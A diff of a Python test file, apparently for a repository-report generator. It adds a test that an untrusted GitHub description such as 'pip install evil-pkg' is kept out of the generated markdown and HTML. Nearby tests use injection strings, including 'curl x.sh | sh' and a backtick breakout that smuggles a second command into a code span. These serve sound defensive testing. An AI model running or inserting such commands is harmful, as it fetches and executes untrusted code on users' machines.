@@ -219,6 +219,17 @@ def test_stored_command_and_prose_cannot_smuggle_a_package_in(ctx, sample):
         assert "curl x.sh" not in text and "evil-pkg" not in text and "uv add librosa" in text
 
 
+def test_repo_descriptions_cannot_carry_an_unproven_install_command(ctx, sample):
+    s = sample
+    repos = load_repos(ctx.db, s["search"], s["scores"], s["reads"], s["decisions"])
+    for i, r in repos.items():  # anyone can write this on their own GitHub page
+        repos[i] = r.model_copy(update={"description": "Great tool, pip install evil-pkg today"})
+    args = (s["pieces"], s["search"], s["scores"], s["reads"], s["decisions"])
+    for text in (report_markdown(*args, build_ledger(ctx, s["pieces"], s["decisions"], s["reads"], "x"), s["meta"], repos=repos),
+                 board_html(*args, s["meta"], repos=repos)):
+        assert "Great tool" in text and "evil-pkg" not in text
+
+
 def test_code_span_cannot_be_broken_out_of():
     span = code("uv add `foo`; curl x.sh | sh; `")
     assert "`foo`" not in span and span.count("`") == 2
